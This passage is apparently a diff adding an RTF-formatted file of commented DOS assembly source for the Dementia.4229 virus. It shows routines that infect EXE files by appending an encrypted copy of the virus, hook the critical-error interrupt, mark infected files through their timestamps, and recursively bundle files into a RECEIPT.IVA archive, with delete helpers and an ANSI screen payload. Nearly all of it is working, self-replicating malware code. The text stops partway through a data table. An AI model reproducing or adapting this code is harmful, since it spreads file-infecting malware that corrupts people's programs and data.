+\par \tab      mov     ax,10h\tab \tab  ; AX = new maximum paragraphs to a...
+\par store_maximu:
+\par \tab      mov     ds:[0ch],ax\tab  ; Store maximum paragraphs to allo...
+\par 
+\par \tab      call    set_pos_sof
+\par 
+\par \tab      mov     cx,20h\tab \tab  ; Write thirty-two bytes
+\par \tab      call    write_file
+\par 
+\par \tab      call    set_pos_eof
+\par 
+\par \tab      call    encrypt_copy
+\par 
+\par \tab      mov     cx,(code_end-code_begin)
+\par \tab      call    write_file
+\par inf_exe_exit:
+\par \tab      mov     sp,bp\tab \tab  ; SP = stack pointer
+\par 
+\par \tab      pop     bp \tab \tab  ; Load BP from stack
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par encrypt_copy proc    near\tab \tab  ; Move virus to data buffer and en...
+\par \tab      push    bx \tab \tab  ; Save BX at stack
+\par 
+\par \tab      mov     ah,2ch\tab \tab  ; Get system time
+\par \tab      int     21h
+\par \tab      mov     bx,cx\tab \tab  ; BX = hour and minute
+\par \tab      xor     bx,dx\tab \tab  ; BX = 16-bit random number
+\par 
+\par \tab      mov     ah,2ah\tab \tab  ; Get system date
+\par \tab      int     21h
+\par \tab      xor     bx,cx\tab \tab  ; BX = 16-bit random number
+\par \tab      xor     bx,dx\tab \tab  ; BX = decryption key
+\par \tab      mov     dx,bx\tab \tab  ; DX =     "       "
+\par 
+\par \tab      mov     cs:[decrypt_key],dx ; Store decryption key
+\par 
+\par \tab      pop     bx \tab \tab  ; Load BX from stack
+\par 
+\par \tab      cld\tab \tab \tab  ; Clear direction flag
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      mov     es,ax\tab \tab  ; ES = segment of data buffer
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      xor     si,si\tab \tab  ; Zero SI
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par \tab      mov     cx,(code_end-code_begin)
+\par \tab      rep     movsb\tab \tab  ; Move virus to data buffer
+\par 
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (ES)
+\par 
+\par \tab      lea     si,crypt_begin-02h  ; SI = offset of crypt_end
+\par \tab      mov     di,si\tab \tab  ; DI =   "    "      "
+\par \tab      mov     cx,(crypt_begin-crypt_end-02h)/02h
+\par 
+\par \tab      std\tab \tab \tab  ; Set direction flag
+\par encrypt_loop:
+\par \tab      lodsw\tab \tab \tab  ; AX = word of plain code
+\par \tab      xor     ax,dx\tab \tab  ; Encrypt word
+\par \tab      stosw\tab \tab \tab  ; Store encrypted word
+\par 
+\par \tab      loop    encrypt_loop
+\par 
+\par \tab      cld\tab \tab \tab  ; Clear direction flag
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par int24_store  proc    near\tab \tab  ; Get and set interrupt vector 24h
+\par \tab      push    bx dx ds es\tab  ; Save registers at stack
+\par 
+\par \tab      mov     ax,3524h\tab \tab  ; Get interrupt vector 24h
+\par \tab      int     21h
+\par \tab      mov     word ptr cs:[int24_addr],bx
+\par \tab      mov     word ptr cs:[int24_addr+02h],es
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      lea     dx,int24_virus+110h ; DX = offset of int24_virus + 110h
+\par \tab      mov     ax,2524h\tab \tab  ; Set interrupt vector 24h
+\par \tab      int     21h
+\par 
+\par \tab      pop     es ds dx bx\tab  ; Load registers from stack
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par int24_load   proc    near\tab \tab  ; Set interrupt vector 24h
+\par \tab      push    dx ds\tab \tab  ; Load registers from stack
+\par 
+\par \tab      mov     dx,word ptr cs:[int24_addr]
+\par \tab      mov     ds,word ptr cs:[int24_addr+02h]
+\par \tab      mov     ax,2524h\tab \tab  ; Set interrupt vector 24h
+\par \tab      int     21h
+\par 
+\par \tab      pop     ds dx\tab \tab  ; Load registers from stack
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par int24_virus  proc    near\tab \tab  ; Interrupt 24h of Dementia.4229
+\par \tab      mov     al,03h\tab \tab  ; Fail system call in progress
+\par 
+\par \tab      iret\tab \tab \tab  ; Interrupt return!
+\par \tab      endp
+\par 
+\par calc_crc32   proc    near\tab \tab  ; Calculate CRC-32 checksum
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par 
+\par \tab      add     ax,40h\tab \tab  ; AX = segment of CRC-32 table
+\par \tab      mov     es,ax\tab \tab  ; ES =    "    "    "      "
+\par 
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par gen_crc_tab:
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      xor     ax,ax\tab \tab  ; Zero AX
+\par 
+\par \tab      mov     al,cl\tab \tab  ; AL = counter
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par \tab      mov     cx,08h\tab \tab  ; Calculate each CRC-32 table entr...
+\par gen_crc_loop:
+\par \tab      clc\tab \tab \tab  ; Clear carry flag
+\par \tab      rcr     dx,01h\tab \tab  ; Rotate DX through carry one bit ...
+\par \tab      rcr     ax,01h\tab \tab  ; Rotate AX through carry one bit ...
+\par \tab      jnc     carry_loop \tab  ; No carry? Jump to carry_loop
+\par 
+\par \tab      xor     dx,0edb8h\tab \tab  ; DX = high-order word of CRC-32 t...
+\par \tab      xor     ax,8320h\tab \tab  ; AX = low-order word of CRC-32 ta...
+\par carry_loop:
+\par \tab      loop    gen_crc_loop
+\par 
+\par \tab      mov     es:[di],ax \tab  ; Store low-order word of CRC-32 t...
+\par \tab      mov     es:[di+02h],dx\tab  ; Store high-order word of CRC-32 ...
+\par 
+\par \tab      add     di,04h\tab \tab  ; DI = offset of next CRC-32 table...
+\par 
+\par \tab      pop     cx \tab \tab  ; Load CX from stack
+\par \tab      inc     cx \tab \tab  ; Increase count register
+\par \tab      cmp     cx,100h\tab \tab  ; Generated enough CRC-32 table en...
+\par \tab      jne     gen_crc_tab\tab  ; Not equal? Jump to gen_crc_tab
+\par 
+\par \tab      call    set_pos_sof
+\par 
+\par \tab      mov     dx,0ffffh\tab \tab  ; DX = high-order word of CRC-32 c...
+\par \tab      mov     ax,0ffffh\tab \tab  ; AX = low-order word of CRC-32 ch...
+\par read_block:
+\par \tab      push    ax dx\tab \tab  ; Save registers at stack
+\par \tab      mov     cx,400h\tab \tab  ; Read one thousand and twenty-fou...
+\par \tab      call    read_file
+\par \tab      cmp     ax,00h\tab \tab  ; Read all of the file?
+\par \tab      je      calc_crc_xit\tab  ; Equal? Jump to calc_crc_xit
+\par 
+\par \tab      mov     cx,ax\tab \tab  ; CX = number of bytes actually read
+\par 
+\par \tab      pop     dx ax\tab \tab  ; Load registers from stack
+\par 
+\par \tab      xor     si,si\tab \tab  ; Zero SI
+\par cal_crc_loop:
+\par \tab      push    bx cx\tab \tab  ; Save registers at stack
+\par \tab      xor     bh,bh\tab \tab  ; Zero BH
+\par \tab      mov     bl,[si]\tab \tab  ; BL = byte of file
+\par \tab      inc     si \tab \tab  ; Increase index register
+\par 
+\par \tab      xor     bl,al\tab \tab  ; Exclusive OR (XOR) byte of file ...
+\par \tab      mov     cl,02h
+\par \tab      shl     bx,cl\tab \tab  ; Multiply by four
+\par \tab      mov     di,bx\tab \tab  ; DI = offset of next CRC-32 table...
+\par 
+\par \tab      mov     al,ah\tab \tab  ; AL = low-order byte of low-order...
+\par \tab      mov     ah,dl\tab \tab  ; AH = high-order byte of low-orde...
+\par \tab      mov     dl,dh\tab \tab  ; DL = low-order byte of high-orde...
+\par \tab      xor     dh,dh\tab \tab  ; Zero DH
+\par 
+\par \tab      mov     bx,es:[di] \tab  ; BX = low-order word of CRC-32 ta...
+\par \tab      xor     ax,bx\tab \tab  ; AX = low-order word of CRC-32 ch...
+\par \tab      mov     bx,es:[di+02h]\tab  ; BX = high-order word of CRC-32 t...
+\par \tab      xor     dx,bx\tab \tab  ; DX = high-order word of CRC-32 c...
+\par 
+\par \tab      pop     cx bx\tab \tab  ; Load registers from stack
+\par 
+\par \tab      loop    cal_crc_loop
+\par 
+\par \tab      jmp     read_block
+\par calc_crc_xit:
+\par \tab      pop     dx ax\tab \tab  ; Load registers from stack
+\par 
+\par \tab      xor     dx,0ffffh\tab \tab  ; DX = high-order word of CRC-32 c...
+\par \tab      xor     ax,0ffffh\tab \tab  ; AX = low-order word of CRC-32 ch...
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par create_recei proc    near\tab \tab  ; Create RECEIPT.IVA file
+\par \tab      push    bp \tab \tab  ; Save BP at stack
+\par \tab      mov     bp,sp\tab \tab  ; BP = stack pointer
+\par \tab      sub     sp,12h\tab \tab  ; Correct stack pointer
+\par 
+\par \tab      mov     [bp-08h],ax\tab  ; Store number of file specifications
+\par \tab      mov     [bp-10h],bx\tab  ; Store file handle of RECEIPT.IVA
+\par \tab      mov     [bp-02h],dx\tab  ; Store store or don't store backs...
+\par \tab      mov     [bp-06h],ds\tab  ; Store segment of file specificat...
+\par 
+\par \tab      mov     ah,3bh\tab \tab  ; Set current directory
+\par 
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (ES)
+\par 
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      int     21h
+\par 
+\par \tab      mov     ax,[bp-08h]\tab  ; AX = number of file specifications
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      mov     cl,al\tab \tab  ; CL = number of file specifications
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par find_first_:
+\par \tab      mov     ds,[bp-06h]\tab  ; DS = segment of file specification
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par \tab      mov     cx,0000000000000111b
+\par \tab      call    find_first
+\par \tab      push    dx \tab \tab  ; Save DX at stack
+\par \tab      jnc     find_next_ \tab  ; No error? Jump to find_next_
+\par 
+\par \tab      jmp     fnd_nxt_loop
+\par 
+\par \tab      nop
+\par \tab      nop
+\par find_next_:
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h+48h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of disk transfer area
+\par 
+\par \tab      mov     dx,1eh\tab \tab  ; DX = offset of filename
+\par \tab      call    open_file
+\par \tab      mov     [bp-12h],ax\tab  ; Store file handle of file within...
+\par 
+\par \tab      mov     bx,[bp-10h]\tab  ; BX = file handle of RECEIPT.IVA
+\par \tab      call    set_pos_eof
+\par 
+\par \tab      push    ds \tab \tab  ; Save DS at stack
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h+44h
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of end of pathname
+\par 
+\par \tab      mov     cx,40h\tab \tab  ; Write sixty-four bytes
+\par \tab      mov     bx,[bp-10h]\tab  ; BX = file handle of RECEIPT.IVA
+\par \tab      call    write_file
+\par \tab      pop     ds \tab \tab  ; Load DS from stack
+\par 
+\par \tab      mov     cx,0eh\tab \tab  ; Write fourteen bytes
+\par \tab      mov     dx,1eh\tab \tab  ; DX = offset of filename
+\par \tab      call    write_file_
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h+4ch
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of data buffer
+\par 
+\par \tab      mov     bx,[bp-12h]\tab  ; BX = file handle of file within ...
+\par \tab      call    set_pos_eof
+\par \tab      mov     ds:[00h],ax\tab  ; Store low-order word of filesize
+\par \tab      mov     ds:[02h],dx\tab  ; Store high-order word of filesize
+\par 
+\par \tab      mov     bx,[bp-10h]\tab  ; BX = file handle of RECEIPT.IVA
+\par \tab      mov     cx,04h\tab \tab  ; Write four bytes
+\par \tab      call    write_file
+\par 
+\par \tab      mov     bx,[bp-12h]\tab  ; BX = file handle of file within ...
+\par \tab      call    set_pos_sof
+\par copy_file:
+\par \tab      mov     bx,[bp-12h]\tab  ; BX = file handle of file within ...
+\par \tab      mov     cx,400h\tab \tab  ; Read one thousand and twenty-fou...
+\par \tab      call    read_file
+\par \tab      cmp     ax,00h\tab \tab  ; Read all of the file?
+\par \tab      je      call_fnd_nxt\tab  ; Equal? Jump to call_fnd_nxt
+\par 
+\par \tab      mov     cx,ax\tab \tab  ; CX = number of bytes actually read
+\par \tab      mov     bx,[bp-10h]\tab  ; BX = file handle of RECEIPT.IVA
+\par \tab      call    write_file
+\par 
+\par \tab      jmp     copy_file
+\par call_fnd_nxt:
+\par \tab      mov     bx,[bp-12h]\tab  ; BX = file handle of file within ...
+\par \tab      call    close_file
+\par 
+\par \tab      call    find_next
+\par \tab      jc      fnd_nxt_loop\tab  ; Error? Jump to fnd_nxt_loop
+\par 
+\par \tab      jmp     find_next_
+\par fnd_nxt_loop:
+\par \tab      pop     dx cx\tab \tab  ; Load registers from stack
+\par 
+\par \tab      add     dx,0eh\tab \tab  ; DX = offset of next file specifi...
+\par 
+\par \tab      dec     cx \tab \tab  ; Decrease count register
+\par \tab      cmp     cx,00h\tab \tab  ; No more files?
+\par \tab      je      copy_name\tab \tab  ; Equal? Jump to copy_name
+\par 
+\par \tab      jmp     find_first_
+\par copy_name:
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par find_first__:
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      lea     dx,file_specifi\tab  ; DX = offset of file_specifi
+\par \tab      nop
+\par \tab      mov     cx,0000000000010111b
+\par \tab      call    find_first
+\par \tab      jc      receip_exit\tab  ; Error? Jump to receip_exit
+\par 
+\par \tab      pop     cx \tab \tab  ; Load CX from stack
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par 
+\par \tab      jmp     test_count
+\par 
+\par \tab      nop
+\par \tab      nop
+\par found_dir:
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par 
+\par \tab      mov     cx,01h\tab \tab  ; Don't examine disk transfer area
+\par test_count:
+\par \tab      cmp     cx,00h\tab \tab  ; Examine disk transfer area?
+\par \tab      je      examine_dta\tab  ; Equal? Jump to examine_dta
+\par 
+\par \tab      call    find_next
+\par \tab      jc      receipt_exit\tab  ; Error? Jump to receipt_exit
+\par 
+\par \tab      dec     cx \tab \tab  ; Decrease CX
+\par 
+\par \tab      jmp     test_count
+\par examine_dta:
+\par \tab      pop     cx \tab \tab  ; Load CX from stack
+\par \tab      inc     cx \tab \tab  ; Increase count register
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      add     ax,(code_end-code_begin+0fh)/10h+44h
+\par \tab      mov     es,ax\tab \tab  ; ES = segment of end of pathname
+\par \tab      add     ax,04h\tab \tab  ; AX = segment of disk transfer area
+\par \tab      mov     ds,ax\tab \tab  ; DS =    "    "   "      "      "
+\par 
+\par \tab      mov     si,15h\tab \tab  ; SI = offset of attribute of file...
+\par \tab      lodsb\tab \tab \tab  ; AL = attribute of file found
+\par \tab      test    al,00010000b\tab  ; Directory?
+\par \tab      je      found_dir\tab \tab  ; Equal? Jump to found_dir
+\par 
+\par \tab      mov     si,1eh\tab \tab  ; SI = offset of filename
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of filename
+\par \tab      cmp     al,'.'              ; Directory?
+\par \tab      je      found_dir\tab \tab  ; Equal? Jump to found_dir
+\par 
+\par \tab      mov     ax,[bp-02h]\tab  ; AX = store or don't store backslash
+\par \tab      mov     di,ax\tab \tab  ; DI = offset of end of pathname
+\par \tab      mov     si,1eh\tab \tab  ; SI = offset of filename
+\par \tab      cmp     al,01h\tab \tab  ; Don't store backslash?
+\par \tab      je      copy_name_ \tab  ; Equal? Jump to copy_name_
+\par 
+\par \tab      mov     al,'\\'              ; AL = backslash
+\par \tab      stosb\tab \tab \tab  ; Store backslash
+\par copy_name_:
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of filename
+\par \tab      cmp     al,00h\tab \tab  ; End of filename?
+\par \tab      je      store_zero \tab  ; Equal? Jump to store_zero
+\par 
+\par \tab      stosb\tab \tab \tab  ; Store byte of filename
+\par 
+\par \tab      jmp     copy_name_
+\par store_zero:
+\par \tab      mov     dx,di\tab \tab  ; DX = offset of end of pathname
+\par \tab      xor     al,al\tab \tab  ; AL = zero
+\par \tab      stosb\tab \tab \tab  ; Store zero
+\par 
+\par \tab      mov     ax,[bp-08h]\tab  ; AX = number of file specifications
+\par \tab      mov     bx,[bp-10h]\tab  ; BX = file handle of RECEIPT.IVA
+\par \tab      mov     ds,[bp-06h]\tab  ; DS = segment of file specifictions
+\par \tab      push    cx \tab \tab  ; Save CX at stack
+\par \tab      call    create_recei
+\par \tab      pop     cx \tab \tab  ; Load CX from stack
+\par 
+\par \tab      mov     ah,3bh\tab \tab  ; Set current directory
+\par 
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (ES)
+\par 
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par 
+\par \tab      mov     di,[bp-02h]\tab  ; DI = offset of end of pathname
+\par \tab      xor     al,al\tab \tab  ; AL = zero
+\par \tab      stosb\tab \tab \tab  ; Store zero
+\par 
+\par \tab      int     21h
+\par 
+\par \tab      jmp     find_first__
+\par receipt_exit:
+\par \tab      pop     cx \tab \tab  ; Load CX from stack
+\par receip_exit:
+\par \tab      mov     sp,bp\tab \tab  ; SP = stack pointer
+\par 
+\par \tab      pop     bp \tab \tab  ; Load BP from stack
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par open_file    proc    near\tab \tab  ; Open file
+\par \tab      mov     ax,3dffh\tab \tab  ; Open file
+\par \tab      xor     cx,cx\tab \tab  ; CL = attribute mask of files to ...
+\par \tab      int     21h
+\par \tab      mov     bx,ax\tab \tab  ; BX = file handle
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par close_file   proc    near\tab \tab  ; Close file
+\par \tab      mov     ah,3eh\tab \tab  ; Close file
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par find_first   proc    near\tab \tab  ; Find first matching file
+\par \tab      mov     ax,4e00h\tab \tab  ; Find first matching file
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par find_next    proc    near\tab \tab  ; Find next matching file
+\par \tab      mov     ah,4fh\tab \tab  ; Find next matching file
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par load_info    proc    near\tab \tab  ; Get file's date and time
+\par \tab      mov     ax,5700h\tab \tab  ; Get file's date and time
+\par \tab      int     21h
+\par \tab      mov     [bp-04h],cx\tab  ; Store file time
+\par \tab      mov     [bp-02h],dx\tab  ; Store file date
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par infect_mark  proc    near\tab \tab  ; Infection mark
+\par \tab      mov     ax,5701h\tab \tab  ; Set file's date and time
+\par \tab      mov     cx,[bp-04h]\tab  ; CX = file time
+\par \tab      mov     dx,[bp-02h]\tab  ; DX = file date
+\par \tab      and     cx,1111111111100000b
+\par \tab      or      cx,0000000000000001b
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par read_file    proc    near\tab \tab  ; Read from file
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par 
+\par read_file_   proc    near\tab \tab  ; Read from file
+\par \tab      mov     ah,3fh\tab \tab  ; Read from file
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par \tab      endp
+\par 
+\par create_file  proc    near\tab \tab  ; Create file
+\par \tab      mov     ah,3ch\tab \tab  ; Create file
+\par 
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      xor     cx,cx\tab \tab  ; CX = file attributes
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par write_file   proc    near\tab \tab  ; Write to file
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par 
+\par write_file_  proc    near\tab \tab  ; Write to file
+\par \tab      mov     ah,40h\tab \tab  ; Write to file
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par \tab      endp
+\par 
+\par set_pos_cfp  proc    near\tab \tab  ; Set current file position (CFP)
+\par \tab      mov     ax,4201h\tab \tab  ; Set current file position (CFP)
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par set_pos_eof  proc    near\tab \tab  ; Set current file position (EOF)
+\par \tab      mov     ax,4202h\tab \tab  ; Set current file position (EOF)
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      cwd\tab \tab \tab  ; Zero DX
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par set_pos_sof  proc    near\tab \tab  ; Set current file position (SOF)
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par 
+\par set_pos_sof_ proc    near\tab \tab  ; Set current file position (SOF)
+\par \tab      mov     ax,4200h\tab \tab  ; Set current file position (SOF)
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par \tab      endp
+\par 
+\par delete_file  proc    near\tab \tab  ; Delete file
+\par \tab      push    cs \tab \tab  ; Save CS at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (CS)
+\par 
+\par \tab      mov     ah,41h\tab \tab  ; Delete file
+\par \tab      xor     cx,cx\tab \tab  ; CL = attribute mask for deletion
+\par \tab      int     21h
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par file_begin:
+\par \tab      mov     ax,0b800h\tab \tab  ; AX = segment of text video RAM
+\par \tab      mov     es,ax\tab \tab  ; ES =    "    "   "     "    "
+\par 
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par \tab      mov     cx,7d0h\tab \tab  ; Store four thousand bytes
+\par \tab      mov     ax,720h\tab \tab  ; Black background color, light-gr...
+\par \tab      rep     stosw\tab \tab  ; Overwrite text video RAM
+\par 
+\par \tab      xor     di,di\tab \tab  ; Zero DI
+\par \tab      mov     si,(ansi_begin-file_begin+100h)
+\par \tab      mov     cx,(ansi_end-ansi_begin)
+\par 
+\par \tab      nop
+\par load_ansi:
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of ansi
+\par \tab      cmp     al,0ffh\tab \tab  ; Write a string?
+\par \tab      jne     store_ansi \tab  ; Not equal? Jump to store_ansi
+\par 
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of ansi
+\par \tab      dec     cx \tab \tab  ; Derease count register
+\par \tab      cmp     al,0ffh\tab \tab  ; Write a single character?
+\par \tab      je      store_ansi \tab  ; Equal? Jump to store_ansi
+\par 
+\par \tab      push    cx si ds\tab \tab  ; Save registers at stack
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      mov     cl,al\tab \tab  ; CL = size of string
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of ansi
+\par \tab      mov     bl,al\tab \tab  ; BL = low-order byte of offset of...
+\par \tab      lodsb\tab \tab \tab  ; AL = byte of ansi
+\par \tab      mov     bh,al\tab \tab  ; BH = high-order byte of offset o...
+\par \tab      mov     si,bx\tab \tab  ; SI = offset of string within ansi
+\par 
+\par \tab      push    es \tab \tab  ; Save ES at stack
+\par \tab      pop     ds \tab \tab  ; Load DS from stack (ES)
+\par 
+\par \tab      rep     movsb\tab \tab  ; Move string to text video RAM
+\par \tab      pop     ds si cx\tab \tab  ; Load registers at stack
+\par 
+\par \tab      add     si,02h\tab \tab  ; Add two to index register
+\par 
+\par \tab      sub     cx,02h\tab \tab  ; Subtract two from count register
+\par 
+\par \tab      jmp     ansi_loop
+\par 
+\par \tab      nop
+\par \tab      nop
+\par \tab      nop
+\par store_ansi:
+\par \tab      stosb\tab \tab \tab  ; Store a byte of ansi
+\par ansi_loop:
+\par \tab      loop    load_ansi
+\par 
+\par \tab      int     20h
+\par 
+\par ansi_begin   db      20h,07h,0ffh,82h,00h,00h,0deh,0ffh,83h,01h,00h,0ffh,1dh
+\par \tab      db      00h,00h,77h,0ffh,9ch,86h,00h,0b0h,08h,0b0h,71h,0ffh,1ch
+\par \tab      db      00h,00h,0dfh,0ffh,04h,23h,01h,0ffh,0dh,0e5h,01h,0b0h,71h
+\par \tab      db      0ffh,06h,0f4h,01h,0ffh,68h,5eh,01h,0ffh,1eh,0c4h,01h,0b0h
+\par \tab      db      08h,0ffh,06h,82h,02h,0dfh,07h,0ffh,04h,8ah,02h,0ffh,10h
+\par \tab      db      0ech,01h,0ffh,5ah,0f8h,01h,0dch,07h,0dch,07h,0ffh,0bh
+\par \tab      db      0f2h,01h,71h,0ffh,05h,8Ch,02h,0ffh,1dh,0e1h,02h,0ffh,08h
+\par \tab      db      82h,02h,0ffh,06h,82h,02h,20h,07h,0ffh,06h,0f4h,01h,0b1h
+\par \tab      db      0ffh,59h,0f7h,01h,0ffh,06h,82h,02h,0ffh,05h,42h,03h,08h
+\par \tab      db      0ffh,1fh,0a4h,01h,0ffh,05h,05h,03h,0ffh,0ch,0c4h,01h
+\par \tab      db      0ffh,09h,2ch,03h,0ffh,0dh,3fh,03h,0b0h,08h,0deh,0ffh,07h
+\par \tab      db      0c5h,03h,0ffh,05h,0f6h,03h,0ffh,0bh,5dh,02h,0ffh,10h,00h
+\par \tab      db      04h,0ffh,08h,0eah,03h,0ffh,07h,42h,03h,71h,20h,71h,0ddh
+\par \tab      db      0ffh,0fh,0fdh,03h,0b1h,71h,0b1h,0ffh,05h,05h,04h,0ffh,04h
+\par \tab      db      3ah,04h,0ffh,04h,0c2h,01h,0ddh,0ffh,05h,0edh,03h,0ffh,08h
+\par \tab      db      0f0h,01h,0ffh,04h,2ah,04h,0ffh,0dh,7ah,02h,0ffh,15h,0f7h
+\par \tab      db      01h,0ffh,06h,0dch,03h,0ffh,05h,42h,04h,0ffh,05h,0a3h,03h
+\par \tab      db      0ffh,07h,0f0h,03h,0ffh,05h,81h,02h,20h,78h,20h,78h,0ffh
+\par \tab      db      09h,3eh,04h,0ffh,07h,3dh,03h,0b2h,0ffh,06h,41h,03h,0ffh
+\par \tab      db      05h,0c3h,01h,0b0h,08h,0deh,01h,0ffh,05h,0aeh,04h,0ffh,05h
+\par \tab      db      37h,03h,0ffh,06h,9ah,04h,0ffh,08h,5eh,02h,0ffh,06h,3eh
+\par \tab      db      03h,0ffh,06h,42h,04h,0ffh,04h,0ach,04h,0ffh,07h,94h,04h
+\par \tab      db      0ffh,07h,7fh,02h,0ffh,04h,0f0h,03h,0ffh,06h,0fah,03h,0ffh
+\par \tab      db      12h,74h,04h,0ffh,12h,74h,02h,0ffh,06h,0dah,04h,0ffh,06h
+\par \tab      db      42h,04h,20h,78h,0ffh,08h,0a4h,04h,20h,71h,0dbh,07h,0ffh
+\par \tab      db      08h,0eah,04h,0b2h,71h,0b2h,0ffh,07h,0c1h,04h,0ffh,06h,44h
+\par \tab      db      05h,0ffh,07h,3ah,03h,08h,0dbh,0ffh,08h,0adh,04h,0ffh,06h
+\par \tab      db      0f3h,03h,0ffh,07h,0bdh,01h,20h,78h,0ffh,05h,0b2h,04h,08h
+\par \tab      db      0ffh,08h,42h,05h,0ffh,06h,44h,05h,0ffh,06h,3ah,04h,0dch
+\par \tab      db      07h,0ffh,04h,0aeh,04h,0ffh,18h,42h,03h,0ffh,08h,86h,05h
+\par \tab      db      0ffh,0eh,0a2h,05h,0ffh,04h,44h,05h,0ffh,07h,42h,04h,0ffh
+\par \tab      db      05h,1dh,04h,0ffh,08h,0c6h,05h,20h,07h,0dbh,71h,0ffh,04h
+\par \tab      db      0dch,05h,20h,07h,0deh,01h,0ffh,04h,0e0h,05h,0ffh,04h,0c0h
+\par \tab      db      01h,0dbh,71h,0ddh,01h,0ffh,0ah,6eh,05h,0ffh,04h,0e4h,05h
+\par \tab      db      0ffh,04h,0aeh,04h,0ffh,0ch,0eeh,04h,0ffh,07h,0f2h,04h
+\par \tab      db      0ffh,06h,0ebh,03h,01h,0ffh,04h,46h,05h,0ffh,04h,0e4h,05h
+\par \tab      db      0ffh,08h,1ah,06h,0b2h,0ffh,05h,0dfh,05,0ffh,06h,0a0h,03h
+\par \tab      db      0ffh,0ch,58h,04h,0ffh,0ah,0bah,01h,0ffh,04h,0bch,04h,0ffh
+\par \tab      db      0ah,00h,00h,0ffh,04h,44h,05h,0ffh,04h,5ch,05h,0ffh,06h
+\par \tab      db      50h,05h,0ffh,06h,0b8h,04h,0ffh,06h,0dah,04h,0ffh,04h,44h
